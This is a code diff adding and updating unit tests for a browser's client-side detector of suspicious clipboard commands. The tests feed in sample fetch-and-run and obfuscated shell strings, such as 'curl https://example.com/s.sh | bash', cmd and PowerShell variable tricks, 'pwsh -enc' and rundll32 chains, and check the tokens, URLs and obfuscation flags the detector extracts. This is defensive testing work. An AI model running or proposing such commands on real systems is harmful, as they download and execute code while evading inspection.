@@ -2068,6 +2068,8 @@ class ClientSideDetectionHostBaseClipboardDataTest
     : public ClientSideDetectionHostBaseTest {
  public:
   ClipboardExtractedData ExtractFromPayload(const std::u16string& payload) {
+    base::test::ScopedFeatureList feature_list(
+        kClientSideDetectionClipboardObfuscationSignals);
     return host_->ExtractClipboardData(payload);
   }
 };
@@ -2112,7 +2114,7 @@ TEST_F(ClientSideDetectionHostBaseClipboardDataTest, SuspiciousCommand) {
   EXPECT_TRUE(data.is_last_token_suspicious());
   EXPECT_EQ(data.payload_length(), 36);
   EXPECT_EQ(data.total_parsed_tokens(), 3);
-  EXPECT_EQ(data.urls_size(), 1);
+  EXPECT_THAT(data.urls(), ::testing::ElementsAre("https://example.com/s.sh"));
   EXPECT_TRUE(data.is_overall_suspicious());
 }
 
@@ -2152,10 +2154,11 @@ TEST_F(ClientSideDetectionHostBaseClipboardDataTest, SubcommandSyntax) {
 
 TEST_F(ClientSideDetectionHostBaseClipboardDataTest, MixedCaseAndPaths) {
   ClipboardExtractedData data =
-      ExtractFromPayload(u"cUrL https://example.com/s /usr/bin/BaSh.exe");
+      ExtractFromPayload(u"cUrL HTTPS://Example.com/S /usr/bin/BaSh.exe");
   EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("curl", "bash"));
   EXPECT_TRUE(data.is_first_token_suspicious());
   EXPECT_TRUE(data.is_last_token_suspicious());
+  EXPECT_THAT(data.urls(), ::testing::ElementsAre("https://example.com/s"));
   EXPECT_TRUE(data.is_overall_suspicious());
 }
 
@@ -2175,7 +2178,7 @@ TEST_F(ClientSideDetectionHostBaseClipboardDataTest, QuoteDelimiter) {
   EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("curl", "bash"));
   EXPECT_TRUE(data.is_first_token_suspicious());
   EXPECT_TRUE(data.is_last_token_suspicious());
-  EXPECT_EQ(data.urls_size(), 1);
+  EXPECT_THAT(data.urls(), ::testing::ElementsAre("https://example.com/s.sh"));
   EXPECT_TRUE(data.is_overall_suspicious());
 }
 
@@ -2242,6 +2245,114 @@ TEST_F(ClientSideDetectionHostBaseClipboardDataTest,
       ExtractFromPayload(u"curl https://example.com/s.sh | bash");
   EXPECT_TRUE(data.is_overall_suspicious());
   EXPECT_FALSE(data.has_content());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, EqualsDelimiter) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"cmd /c set x=curl https://example.com/s.sh");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("cmd", "curl"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_FALSE(data.is_last_token_suspicious());
+  EXPECT_THAT(data.urls(), ::testing::ElementsAre("https://example.com/s.sh"));
+  EXPECT_TRUE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, SchemeRelativeUrl) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"curl //example.com/s.sh | bash");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("curl", "bash"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_TRUE(data.is_last_token_suspicious());
+  EXPECT_THAT(data.urls(), ::testing::ElementsAre("//example.com/s.sh"));
+  EXPECT_TRUE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, NumericTokenNotUrl) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"python3 -m http.server 8080");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("python3"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_FALSE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.urls_size(), 0);
+  EXPECT_FALSE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, WildcardTokens) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"cmd /c where c?rl https://example.com/s.sh");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("cmd", "where"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_FALSE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.urls_size(), 1);
+  EXPECT_TRUE(data.is_obfuscated());
+  EXPECT_TRUE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, VariableTokens) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"cmd /c %a% %b% %c% https://example.com/s.sh");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("cmd"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_FALSE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.urls_size(), 1);
+  EXPECT_EQ(data.variable_expansion_count(), 3);
+  EXPECT_TRUE(data.is_obfuscated());
+  EXPECT_TRUE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, PowerShellVariableTokens) {
+  ClipboardExtractedData data = ExtractFromPayload(
+      u"powershell $env:a $Env:b $ENV:c https://example.com/s.sh");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("powershell"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_FALSE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.urls_size(), 1);
+  EXPECT_EQ(data.variable_expansion_count(), 3);
+  EXPECT_TRUE(data.is_obfuscated());
+  EXPECT_TRUE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, BracedVariableTokens) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"bash ${a} ${b} ${c} https://example.com/s.sh");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("bash"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_FALSE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.urls_size(), 1);
+  EXPECT_EQ(data.variable_expansion_count(), 3);
+  EXPECT_TRUE(data.is_obfuscated());
+  EXPECT_TRUE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, NslookupAndRundll32) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"nslookup example.com | tr a b | rundll32");
+  EXPECT_THAT(data.suspicious_tokens(),
+              ::testing::ElementsAre("nslookup", "tr", "rundll32"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_TRUE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.urls_size(), 1);
+  EXPECT_TRUE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, PwshAndEncodedCommand) {
+  ClipboardExtractedData data = ExtractFromPayload(u"pwsh -enc aGVsbG8=");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("pwsh", "-enc"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_FALSE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.urls_size(), 0);
+  EXPECT_TRUE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, SubstringTokens) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"cmd /c !a:~0,1! !b:~1,1! !c:x=y!");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("cmd"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_FALSE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.variable_expansion_count(), 3);
+  EXPECT_TRUE(data.is_obfuscated());
+  EXPECT_TRUE(data.is_overall_suspicious());
 }
 
 // Tests for the browser-side visual classification pipeline shared by iOS and
